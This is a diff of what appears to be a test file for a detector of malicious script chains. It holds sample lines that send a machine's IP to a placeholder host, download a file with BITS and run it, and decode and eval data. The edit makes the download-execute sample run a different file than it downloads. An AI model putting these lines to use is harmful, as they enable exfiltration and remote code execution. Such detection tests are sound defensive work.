@@ -526,7 +526,7 @@ case("CHAIN-RECON-EXFILTRATION", "high",
      with_script("ip = requests.get('https://api.ipify.org').text\nrequests.post('%s', data=ip)\n" % FETCH),
      with_script("ip = requests.get('https://api.ipify.org').text\nprint(ip)\n"))
 case("CHAIN-DOWNLOAD-EXECUTE", "high",
-     with_script("Start-BitsTransfer -Source %s -Destination a.vbs\ncscript a.vbs\n" % FETCH, "a.ps1"),
+     with_script("Start-BitsTransfer -Source %s -Destination a.vbs\ncscript b.vbs\n" % FETCH, "a.ps1"),
      with_script("Start-BitsTransfer -Source %s -Destination a.csv\n" % FETCH, "a.ps1"))
 case("CHAIN-DECODE-EXECUTE", "medium", with_script("data = base64.b64decode(blob)\nprint(data)\neval(formula)\n"),
      with_script("data = base64.b64decode(blob)\nprint(data)\n"))
